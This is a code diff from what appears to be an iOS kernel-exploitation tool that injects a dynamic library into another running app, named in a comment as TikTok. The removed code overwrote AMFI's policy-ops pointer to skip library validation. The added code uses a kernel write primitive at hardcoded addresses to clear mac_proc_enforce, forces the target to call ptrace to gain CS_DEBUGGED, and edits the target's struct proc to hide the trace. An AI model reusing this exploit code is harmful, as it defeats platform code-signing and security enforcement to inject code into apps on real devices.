@@ -11655,14 +11655,15 @@ static BOOL RCDuoInjectDylibBodyLocal(
     krw_log_block_t logger, NSError **error) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     NSError *operationError = nil, *sessionError = nil;
-    NSError *amfiSessionError = nil, *amfiRestoreError = nil,
-        *amfiScanError = nil, *amfiCleanupError = nil;
+    NSError *macEnforceError = nil;
     BOOL success = NO, csflagsPatched = NO, readOK = NO, sessionEnded = NO;
     uint64_t ro = 0, rawRo = 0, originalQword = 0, readbackQword = 0;
     uint64_t csflagsPA = 0, csflagsAlias = 0;
     uint32_t originalFlags = 0, patchedFlags = 0;
     uint64_t setjmpFn = 0, mallocFn = 0, getenvFn = 0, strlenFn = 0;
     uint64_t dlopenFn = 0, dlerrorFn = 0, csopsFn = 0;
+    uint64_t ptraceFn = 0, syscallFn = 0, getppidFn = 0, errnoFn = 0;
+    uint64_t mmapFn = 0, mprotectFn = 0;
     uint64_t scratch = 0, pathBuffer = 0, envPtr = 0, callResult = 0;
     uint64_t handle = 0, envLength = 0, envLength2 = 0;
     char envBuf[320] = {0};
@@ -11672,11 +11673,13 @@ static BOOL RCDuoInjectDylibBodyLocal(
     uint8_t *patchedPayload = NULL;
     const uint8_t *stagePayload = payload;
     size_t stagePayloadSize = payloadSize;
-    BOOL amfiOpsPatched = NO;
-    uint64_t amfiOpsAddr = 0, amfiOrigOpsRaw = 0, amfiConfAddr = 0;
-    void *fakeOpsPage = MAP_FAILED;
+    BOOL macEnforceCleared = NO;
+    uint64_t macEnforceSlot = 0, macEnforceOriginal = 0;
     uint8_t table[0x20];
+    uint8_t procBefore[0x800], procAfter[0x800];
     memset(table, 0, sizeof(table));
+    memset(procBefore, 0, sizeof(procBefore));
+    memset(procAfter, 0, sizeof(procAfter));
 
     if (!RCDuoResolveRemoteSymbol("malloc", &mallocFn, &operationError) ||
         !RCDuoResolveRemoteSymbol("getenv", &getenvFn, &operationError) ||
@@ -11684,6 +11687,17 @@ static BOOL RCDuoInjectDylibBodyLocal(
         !RCDuoResolveRemoteSymbol("dlopen", &dlopenFn, &operationError) ||
         !RCDuoResolveRemoteSymbol("dlerror", &dlerrorFn, &operationError) ||
         !RCDuoResolveRemoteSymbol("csops", &csopsFn, &operationError)) {
+        goto cleanup;
+    }
+    (void)RCDuoResolveRemoteSymbol("ptrace", &ptraceFn, NULL);
+    (void)RCDuoResolveRemoteSymbol("syscall", &syscallFn, NULL);
+    (void)RCDuoResolveRemoteSymbol("getppid", &getppidFn, NULL);
+    (void)RCDuoResolveRemoteSymbol("__error", &errnoFn, NULL);
+    (void)RCDuoResolveRemoteSymbol("mmap", &mmapFn, NULL);
+    (void)RCDuoResolveRemoteSymbol("mprotect", &mprotectFn, NULL);
+    if (!ptraceFn && !syscallFn) {
+        operationError = RCError(280,
+            @"neither ptrace nor syscall was available in the target");
         goto cleanup;
     }
     if (!RCDuoResolveRemoteSymbol("setjmp", &setjmpFn, NULL)) {
@@ -11843,162 +11857,213 @@ static BOOL RCDuoInjectDylibBodyLocal(
             (const uint8_t *)(uintptr_t)pathBuf, strlen(pathBuf) + 1,
             setjmpFn, logger, &operationError)) goto cleanup;
 
-    /* proc_ro lives in the ZC_READONLY zone: the ANE write primitive cannot
-     * store to it (the parser's indexed store faults on the RO mapping).  Skip
-     * the csflags patch and instead rely on the Team ID forged into the
-     * staged dylib's CodeDirectory matching the target process's Team ID. */
-    RCLog(logger,
-          @"RC DUO INJECT csflags_skip=1 reason=ro-zone team=%@",
-          [NSString stringWithUTF8String:teamID] ?: @"<bad>");
-    /* Temporarily redirect AMFI's MAC policy ops pointer to a zeroed fake
-     * ops table in a Demo-owned page (via its physical-aperture kernel alias).
-     * MACF skips every NULL check hook, so AMFI's library-validation hook is
-     * not run for the duration of dlopen.  The dylib signature stays untouched
-     * and the original ops pointer is restored right after dlopen returns. */
-    fakeOpsPage = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE,
-                       MAP_PRIVATE | MAP_ANON, -1, 0);
-    if (fakeOpsPage == MAP_FAILED) {
-        operationError = RCError(285, @"fake ops page mmap failed");
-        goto cleanup;
-    }
-    memset(fakeOpsPage, 0, 0x4000);
-    (void)mlock(fakeOpsPage, 0x4000);
-    if (!RCReadSessionBegin(&operationError,
-                            @"amfi ops patch read")) goto cleanup;
-    uint64_t amfiSlide = krw_info().kernelSlide;
-    uint64_t amfiDataStart = UINT64_C(0xfffffff00b446908) + amfiSlide;
-    const uint64_t amfiDataSize = 0x6b9;
-    uint8_t amfiData[0x6b9];
-    memset(amfiData, 0, sizeof(amfiData));
-    BOOL amfiReadOK = RCRead(amfiDataStart, amfiData, amfiDataSize,
-                             &operationError, @"amfi data read");
-    RCLog(logger, @"RC DUO INJECT amfi_patch step=data_read ok=%d",
-          amfiReadOK);
-    uint64_t strAMFI = UINT64_C(0xfffffff007678a7a) + amfiSlide;
-    uint64_t strFull1 = UINT64_C(0xfffffff007675e0c) + amfiSlide;
-    uint64_t strFull2 = UINT64_C(0xfffffff007678845) + amfiSlide;
-    if (amfiReadOK) {
-        for (uint32_t off = 0; off + 8 <= amfiDataSize; off += 8) {
-            uint64_t raw = 0;
-            memcpy(&raw, amfiData + off, 8);
-            uint64_t canon = RCPointerForAccess(raw);
-            uint64_t candidate = 0;
-            if (canon == strAMFI && amfiDataStart + off >= amfiDataStart) {
-                candidate = amfiDataStart + off;
-            } else if ((canon == strFull1 || canon == strFull2) && off >= 8) {
-                candidate = amfiDataStart + off - 8;
-            }
-            if (!candidate) continue;
-            uint8_t conf[0x40];
-            memset(conf, 0, sizeof(conf));
-            amfiScanError = nil;
-            if (!RCRead(candidate, conf, sizeof(conf), &amfiScanError,
-                        @"amfi policy conf read")) continue;
-            uint64_t nameRaw = 0, fullRaw = 0, opsRaw = 0;
-            memcpy(&nameRaw, conf + 0x00, 8);
-            memcpy(&fullRaw, conf + 0x08, 8);
-            memcpy(&opsRaw, conf + 0x20, 8);
-            uint64_t nameCanon = RCPointerForAccess(nameRaw);
-            uint64_t fullCanon = RCPointerForAccess(fullRaw);
-            uint64_t opsCanon = RCPointerForAccess(opsRaw);
-            if ((nameCanon == strAMFI || nameCanon == strFull1 ||
-                 nameCanon == strFull2) &&
-                (fullCanon == strAMFI || fullCanon == strFull1 ||
-                 fullCanon == strFull2) &&
-                RCIsKernelPointer(opsCanon)) {
-                amfiConfAddr = candidate;
-                amfiOpsAddr = candidate + 0x20;
-                amfiOrigOpsRaw = opsRaw;
-                RCLog(logger,
-                      @"RC DUO INJECT amfi_patch step=conf_found conf=0x%016llx ops_addr=0x%016llx ops=0x%016llx off=0x%x",
-                      (unsigned long long)amfiConfAddr,
-                      (unsigned long long)amfiOpsAddr,
-                      (unsigned long long)opsCanon, off);
-                break;
+    /* Temporary MAC process-enforcement bypass + PT_TRACE_ME:
+     * cs_allow_invalid(TikTok) sets CS_DEBUGGED in its proc_ro flags and asks
+     * TXM to allow invalid code / debug regions for the address space.  We
+     * clear mac_proc_enforce only for the duration of the ptrace syscall so
+     * mac_proc_check_debug() skips AMFI's debug gate.  The parent process
+     * receives the same cs_allow_invalid call from the kernel. */
+    {
+        uint64_t slide = krw_info().kernelSlide;
+        /* qword at 0xb2f01b0: low dword = another mac_*_enforce, high dword =
+         * mac_proc_enforce (derived from the proc_enforce sysctl_oid). */
+        macEnforceSlot = UINT64_C(0xfffffff00b2f01b0) + slide;
+        BOOL enforceRead = RCRead64(macEnforceSlot, &macEnforceOriginal,
+                                    &macEnforceError,
+                                    @"mac_proc_enforce read");
+        RCLog(logger,
+              @"RC DUO INJECT debug_gate step=enforce_read ok=%d slot=0x%016llx value=0x%016llx",
+              enforceRead, (unsigned long long)macEnforceSlot,
+              (unsigned long long)macEnforceOriginal);
+        if (!enforceRead || (uint32_t)(macEnforceOriginal >> 32) == 0) {
+            operationError = macEnforceError ?: RCError(280,
+                @"unexpected mac_proc_enforce slot contents");
+            goto cleanup;
+        }
+        uint64_t ppid = 0;
+        BOOL ppidCallOK = getppidFn && RCDuoCallRemote(signer, targetThread,
+            targetOriginalOptions, exceptionPort, pending, pendingActive,
+            getppidFn, 0, 0, 0, 0, &ppid, logger, &operationError,
+            @"debug-getppid");
+        RCLog(logger, @"RC DUO INJECT debug_gate target_ppid_ok=%d ppid=%llu",
+              ppidCallOK, (unsigned long long)ppid);
+        /* Snapshot writable struct proc so we can undo P_LTRACED/p_oppid. */
+        BOOL snapBefore = NO;
+        if (RCReadSessionBegin(&operationError, @"proc snapshot before")) {
+            snapBefore = RCRead(targetProc, procBefore, sizeof(procBefore),
+                                &operationError, @"proc snapshot before");
+            NSError *snapEndErr = nil;
+            BOOL ended = RCReadSessionEnd(&snapEndErr,
+                                          @"proc snapshot before");
+            if (!ended) {
+                snapBefore = NO;
+                if (!operationError) operationError = snapEndErr;
             }
         }
-    }
-    if (amfiReadOK && !amfiConfAddr) {
-        RCLog(logger, @"RC DUO INJECT amfi_patch step=conf_not_found");
-        amfiReadOK = NO;
-    }
-    /* Resolve Demo's pmap and the kernel aperture alias of fakeOpsPage. */
-    uint64_t selfProc = 0, amfiRawRo = 0, amfiRawTask = 0;
-    uint64_t amfiRawMap = 0, amfiRawPmap = 0;
-    uint64_t selfPmap = 0, fakePa = 0, fakeAlias = 0;
-    if (amfiReadOK) {
-        gRCProcFindLogger = logger;
-        amfiReadOK = RCResolveProcByPID(getpid(), amfiSlide,
-                                        &selfProc, &operationError) &&
-            RCRead64(selfProc + 0x18, &amfiRawRo, &operationError,
-                     @"amfi self proc_ro") &&
-            RCRead64(RCPointerForAccess(amfiRawRo) + 0x8, &amfiRawTask,
-                     &operationError, @"amfi self pr_task") &&
-            RCRead64(RCPointerForAccess(amfiRawTask) + 0x28, &amfiRawMap,
-                     &operationError, @"amfi self task map") &&
-            RCRead64(RCPointerForAccess(amfiRawMap) + 0x58, &amfiRawPmap,
-                     &operationError, @"amfi self vm_map pmap");
-        selfPmap = amfiReadOK ? RCPointerForAccess(amfiRawPmap) : 0;
-        if (amfiReadOK && !RCIsKernelPointer(selfPmap)) amfiReadOK = NO;
-        if (amfiReadOK) {
-            amfiReadOK = RCDuoWalkPmapVA(selfPmap,
-                                         (uint64_t)(uintptr_t)fakeOpsPage,
-                                         &fakePa, &fakeAlias, NULL,
-                                         &operationError);
+        RCLog(logger, @"RC DUO INJECT debug_gate snap_before=%d", snapBefore);
+        uint64_t zeroedEnforce = macEnforceOriginal & 0xffffffffULL;
+        macEnforceCleared = YES;
+        if (!RCWrite64(macEnforceSlot, zeroedEnforce, &operationError,
+                       @"mac_proc_enforce clear")) {
+            macEnforceCleared = NO;
+            goto cleanup;
+        }
+        uint64_t ptraceRet = ~0ULL;
+        BOOL ptraceCallOK = NO;
+        if (ptraceFn) {
+            ptraceCallOK = RCDuoCallRemote(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                ptraceFn, 0 /* PT_TRACE_ME */, 0, 0, 0, &ptraceRet, logger,
+                &operationError, @"debug-ptrace-trace-me");
+        } else {
+            uint64_t scArgs[5] = { 26 /* SYS_ptrace */, 0, 0, 0, 0 };
+            ptraceCallOK = RCDuoRemoteDispatch(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                syscallFn, scArgs, 5, NULL, 0, &ptraceRet, logger,
+                &operationError, @"debug-ptrace-trace-me-syscall");
+        }
+        /* Restore mac_proc_enforce immediately. */
+        NSError *restoreEnforceError = nil;
+        BOOL enforceRestored = RCWrite64(macEnforceSlot, macEnforceOriginal,
+            &restoreEnforceError, @"mac_proc_enforce restore");
+        if (enforceRestored) {
+            macEnforceCleared = NO;
+        } else {
+            RCLog(logger,
+                  @"RC DUO INJECT debug_gate enforce_restore=FAIL error=%@",
+                  restoreEnforceError.localizedDescription ?: @"unknown");
+            if (!operationError) operationError = restoreEnforceError;
+        }
+        uint32_t ptraceErrno = 0;
+        if (errnoFn) {
+            uint64_t errnoPtr = 0;
+            if (RCDuoCallRemote(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, errnoFn, 0, 0, 0, 0, &errnoPtr, logger,
+                    &operationError, @"debug-errno-ptr") && errnoPtr) {
+                uint8_t eb[4] = {0};
+                if (RCDuoReadTargetMemoryViaAperture(targetProc,
+                        errnoPtr & kDuoUserVAMask, eb, 4, logger, NULL))
+                    memcpy(&ptraceErrno, eb, 4);
+            }
         }
         RCLog(logger,
-              @"RC DUO INJECT amfi_patch step=fake_ops_va page=0x%016llx pa=0x%016llx alias=0x%016llx ok=%d",
-              (unsigned long long)(uintptr_t)fakeOpsPage,
-              (unsigned long long)fakePa, (unsigned long long)fakeAlias,
-              amfiReadOK);
+              @"RC DUO INJECT debug_gate ptrace_ok=%d ret=0x%016llx errno=%u enforce_restored=%d",
+              ptraceCallOK, (unsigned long long)ptraceRet, ptraceErrno,
+              enforceRestored);
+        if (ptraceCallOK && ptraceRet == 0) {
+            /* Read flags immediately after cs_allow_invalid. */
+            uint64_t statusBuf = scratch + 0x100;
+            uint64_t statusRet = 0;
+            uint8_t sb[8] = {0};
+            BOOL sOK = RCDuoCallRemote(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, csopsFn, (uint64_t)(uint32_t)targetPID,
+                    0, statusBuf, 4, &statusRet, logger, &operationError,
+                    @"debug-csops-status-after") &&
+                RCDuoReadTargetMemoryViaAperture(targetProc, statusBuf,
+                    sb, 4, logger, NULL);
+            uint32_t newFlags = sOK ? RCDuoLE32(sb) : 0;
+            RCLog(logger,
+                  @"RC DUO INJECT debug_gate csflags_after ok=%d flags=0x%08x debugged=%d",
+                  sOK, newFlags, (newFlags & 0x10000000U) ? 1 : 0);
+            /* Diff struct proc snapshot, log changes, and undo P_LTRACED and
+             * p_oppid so the target never stops waiting for an absent tracer. */
+            BOOL snapAfter = NO;
+            if (RCReadSessionBegin(&operationError,
+                                   @"proc snapshot after")) {
+                snapAfter = RCRead(targetProc, procAfter,
+                                   sizeof(procAfter), &operationError,
+                                   @"proc snapshot after");
+                NSError *snapEndErr = nil;
+                BOOL ended = RCReadSessionEnd(&snapEndErr,
+                                              @"proc snapshot after");
+                if (!ended) {
+                    snapAfter = NO;
+                    if (!operationError) operationError = snapEndErr;
+                }
+            }
+            uint32_t lflagOff = 0, oppidOff = 0;
+            if (snapAfter) {
+                for (uint32_t off = 0; off + 4 <= sizeof(procAfter); off += 4) {
+                    uint32_t b = 0, a = 0;
+                    memcpy(&b, procBefore + off, 4);
+                    memcpy(&a, procAfter + off, 4);
+                    if (b == a) continue;
+                    RCLog(logger,
+                          @"RC DUO INJECT debug_gate proc_diff off=0x%x before=0x%08x after=0x%08x",
+                          off, b, a);
+                    if (!lflagOff && !(b & 0x400U) && (a & 0x400U) &&
+                        ((b | 0x400U) == a))
+                        lflagOff = off;
+                    if (!oppidOff && ppid && b == 0 &&
+                        a == (uint32_t)ppid)
+                        oppidOff = off;
+                }
+            }
+            if (lflagOff) {
+                uint64_t aligned = targetProc + (lflagOff & ~7U);
+                uint64_t q = 0;
+                if (RCRead64(aligned, &q, &operationError,
+                             @"proc lflag read")) {
+                    uint32_t b = 0;
+                    memcpy(&b, procBefore + lflagOff, 4);
+                    if (lflagOff & 4U)
+                        q = (q & 0xffffffffULL) | ((uint64_t)b << 32);
+                    else
+                        q = (q & ~0xffffffffULL) | b;
+                    if (RCWrite64(aligned, q, &operationError,
+                                  @"proc lflag restore"))
+                        RCLog(logger,
+                              @"RC DUO INJECT debug_gate lflag_restored off=0x%x before=0x%08x",
+                              lflagOff, b);
+                }
+            } else {
+                RCLog(logger, @"RC DUO INJECT debug_gate lflag_not_found");
+            }
+            if (oppidOff) {
+                uint64_t aligned = targetProc + (oppidOff & ~7U);
+                uint64_t q = 0;
+                if (RCRead64(aligned, &q, &operationError,
+                             @"proc oppid read")) {
+                    uint32_t b = 0;
+                    memcpy(&b, procBefore + oppidOff, 4);
+                    if (oppidOff & 4U)
+                        q = (q & 0xffffffffULL) | ((uint64_t)b << 32);
+                    else
+                        q = (q & ~0xffffffffULL) | b;
+                    if (RCWrite64(aligned, q, &operationError,
+                                  @"proc oppid restore"))
+                        RCLog(logger,
+                              @"RC DUO INJECT debug_gate oppid_restored off=0x%x value=0x%08x",
+                              oppidOff, b);
+                }
+            }
+            /* Probe whether anonymous RX mappings now work under TXM. */
+            if (mmapFn && mprotectFn) {
+                uint64_t p = 0, mret = ~0ULL, rret = ~0ULL;
+                BOOL pOK = RCDuoCallRemote(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, mmapFn, 0, 0x4000, 3 /* R|W */,
+                    0x1002 /* PRIVATE|ANON */, &p, logger, &operationError,
+                    @"debug-anon-mmap") &&
+                    RCDuoCallRemote(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, mprotectFn, p & kDuoUserVAMask, 0x4000,
+                    5 /* R|X */, 0, &mret, logger, &operationError,
+                    @"debug-anon-mprotect-rx");
+                (void)rret;
+                RCLog(logger,
+                      @"RC DUO INJECT debug_gate anon_rx_ok=%d page=0x%016llx mprotect_ret=0x%016llx",
+                      pOK, (unsigned long long)(p & kDuoUserVAMask),
+                      (unsigned long long)mret);
+            }
+        }
     }
-    amfiSessionError = nil;
-    BOOL amfiSessionEnded = RCReadSessionEnd(&amfiSessionError,
-                                             @"amfi ops patch read");
-    if (amfiReadOK && !amfiSessionEnded) {
-        operationError = amfiSessionError;
-        amfiReadOK = NO;
-    }
-    if (!amfiReadOK) {
-        if (!operationError) operationError = RCError(285,
-            @"AMFI policy conf/ops resolution failed");
-        RCLog(logger, @"RC DUO INJECT amfi_patch=FAIL error=%@",
-              operationError.localizedDescription ?: @"unknown");
-        goto cleanup;
-    }
-    uint64_t origOpsCanon = RCPointerForAccess(amfiOrigOpsRaw);
-    RCLog(logger,
-          @"RC DUO INJECT amfi_patch conf=0x%016llx ops_addr=0x%016llx orig_ops=0x%016llx fake_ops=0x%016llx",
-          (unsigned long long)amfiConfAddr,
-          (unsigned long long)amfiOpsAddr,
-          (unsigned long long)origOpsCanon,
-          (unsigned long long)fakeAlias);
-    if (fakeAlias <= origOpsCanon && fakeAlias <= amfiOrigOpsRaw) {
-        operationError = RCError(285,
-            @"fake ops alias is not above original ops pointer");
-        goto cleanup;
-    }
-    amfiOpsPatched = YES;
-    if (!RCWriteMonotonicMax64(amfiOpsAddr, fakeAlias, &operationError,
-                               @"amfi ops swap")) goto cleanup;
-    RCLog(logger, @"RC DUO INJECT amfi_ops_patched=1 ops=0x%016llx",
-          (unsigned long long)fakeAlias);
     BOOL dlopenCallOK = RCDuoCallRemote(signer, targetThread,
             targetOriginalOptions, exceptionPort, pending, pendingActive,
             dlopenFn, pathBuffer, 2, 0, 0, &handle, logger,
             &operationError, @"local-dlopen");
-    if (amfiOpsPatched) {
-        amfiRestoreError = nil;
-        if (!RCWrite64(amfiOpsAddr, amfiOrigOpsRaw, &amfiRestoreError,
-                       @"amfi ops restore")) {
-            RCLog(logger, @"RC DUO INJECT amfi_ops_restore=FAIL error=%@",
-                  amfiRestoreError.localizedDescription ?: @"unknown");
-            if (!operationError) operationError = amfiRestoreError;
-        } else {
-            amfiOpsPatched = NO;
-            RCLog(logger, @"RC DUO INJECT amfi_ops_restored=1");
-        }
-    }
     if (!dlopenCallOK) goto cleanup;
     uint64_t canonicalHandle = handle & kDuoUserVAMask;
     if (!handle || !canonicalHandle) {
@@ -12014,21 +12079,17 @@ static BOOL RCDuoInjectDylibBodyLocal(
           handle, targetPID, pathBuf);
     success = YES;
 cleanup:
-    if (amfiOpsPatched) {
-        amfiCleanupError = nil;
-        if (RCWrite64(amfiOpsAddr, amfiOrigOpsRaw, &amfiCleanupError,
-                      @"cleanup amfi ops restore")) {
-            amfiOpsPatched = NO;
-            RCLog(logger, @"RC DUO INJECT cleanup_amfi_ops_restored=1");
+    if (macEnforceCleared) {
+        NSError *enforceCleanupError = nil;
+        if (RCWrite64(macEnforceSlot, macEnforceOriginal,
+                      &enforceCleanupError,
+                      @"cleanup mac_proc_enforce restore")) {
+            macEnforceCleared = NO;
+            RCLog(logger, @"RC DUO INJECT cleanup_enforce_restored=1");
         } else {
-            RCLog(logger, @"RC DUO INJECT cleanup_amfi_ops_restore_failed=1");
-            if (!operationError) operationError = amfiCleanupError;
+            RCLog(logger, @"RC DUO INJECT cleanup_enforce_restore_failed=1");
+            if (!operationError) operationError = enforceCleanupError;
         }
-    }
-    if (fakeOpsPage != MAP_FAILED) {
-        munlock(fakeOpsPage, 0x4000);
-        munmap(fakeOpsPage, 0x4000);
-        fakeOpsPage = MAP_FAILED;
     }
     if (csflagsPatched) {
         NSError *restoreError = nil;
